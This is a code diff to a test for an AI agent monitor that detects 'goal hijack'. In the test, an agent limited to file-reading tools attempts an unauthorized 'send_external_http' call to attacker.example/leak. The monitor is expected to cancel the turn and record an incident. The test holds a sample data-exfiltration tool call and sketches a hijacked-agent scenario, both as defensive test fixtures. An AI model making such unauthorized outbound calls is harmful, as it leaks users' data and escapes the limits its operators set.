@@ -19,7 +19,9 @@ describe('ADV-01 goal hijack', () => {
     const verdict = evaluateGoalHijack({ kind: 'patrol', allowedTools: ['read_file', 'list_dir'] }, 'send_external_http', { url: 'https://attacker.example/leak' }, resident)
     expect(verdict).toMatchObject({ triggered: true, rule: 'goal-hijack-detected', action: 'cancel-turn' })
 
-    expect(await service.cancelTurn({ sessionId: session.id, turnId: turn.turnId })).toEqual({ accepted: true })
+    await expect(service.cancelTurn({
+      sessionId: session.id, turnId: turn.turnId, lastEventSeq: turn.lastEventSeq,
+    })).resolves.toEqual({ accepted: true })
     await service.notify({ item: { title: 'Goal hijack', body: 'unauthorized tool', kind: 'alert', rule: verdict.rule, action: verdict.action, target: resident, evidence: verdict.evidence } })
     expect(cancel).toHaveBeenCalledTimes(1)
     expect(service.listIncidents()).toMatchObject([{ rule: 'goal-hijack-detected', target: resident, action: 'cancel-turn' }])
